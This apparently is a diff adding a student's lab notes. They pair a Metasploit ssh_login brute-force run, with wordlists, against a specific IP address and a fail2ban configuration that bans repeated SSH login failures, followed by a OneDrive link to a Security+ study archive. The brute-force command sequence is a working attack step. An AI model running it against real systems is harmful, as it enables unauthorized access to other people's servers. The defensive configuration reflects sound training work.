@@ -1,0 +1,34 @@
+msf6>
+search ssh_login
+use 0
+show options
+set rhosts 208.8.8.133
+set user_file /home/kali/Desktop/name
+set pass_file /home/kali/Desktop/pass
+set stop_on_success true 
+set verbose true 
+show options
+exploit
+----------------------------------
+SecureCrt:
+sudo dnf -y install fail2ban
+sudo systemctl enable --now fail2ban
+fail2ban-client status
+fail2ban-client status sshd
+sudo nano /etc/fail2ban/jail.local
+
+[sshd]
+
+enabled = true
+port = ssh
+logpath = /var/log/secure
+maxretry = 5
+bantime = 300
+findtime = 60
+action = firewallcmd-allports
+------------------------------
+sudo systemctl restart fail2ban
+
+
+https://onedrive.live.com/?id=%2Fpersonal%2Fdbcbc2e30e35c245%2FDocuments%2FSY0%2D701%20%2D%20November%202026%2Ezip&listurl=%2Fpersonal%2Fdbcbc2e30e35c245%2FDocuments&e=Ic1zQD&fbclid=IwY2xjawVg90RleHRuA2FlbQIxMABwZG9mBWJyaWQRMTY5REtXREFsWU51SVpwYjFzcnRjBmFwcF9pZBAyMjIwMzkxNzg4MjAwODkyAAEfp93vu5vWA6BOLWnrQM8UZufBSUz6lMHPRDWg22LhMd3x5I0HS1M2V%2D%2DhTkw%5Faem%5FNqgeEIdfl7w%5FJTxRkRcs2g&parent=%2Fpersonal%2Fdbcbc2e30e35c245%2FDocuments&redeem=aHR0cHM6Ly8xZHJ2Lm1zL3UvYy9kYmNiYzJlMzBlMzVjMjQ1L0lRREh5TG8xUVplWlJJbTJydlVMN3dTcEFWRjMyYzZJMnU4Qm1MaVZueW4ybnhzP2U9SWMxelFEJmZiY2xpZD1Jd1kyeGphd1ZnOTBSbGVIUnVBMkZsYlFJeE1BQndaRzltQldKeWFXUVJNVFk1UkV0WFJFRnNXVTUxU1Zwd1lqRnpjblJqQm1Gd2NGOXBaQkF5TWpJd016a3hOemc0TWpBd09Ea3lBQUVmcDkzdnU1dldBNkJPTFduclFNOFVadWZCU1V6NmxNSFBSRFdnMjJMaE1kM3g1STBIUzFNMlYtLWhUa3dfYWVtX05xZ2VFSWRmbDd3X0pUeFJrUmNzMmc&ga=1
+
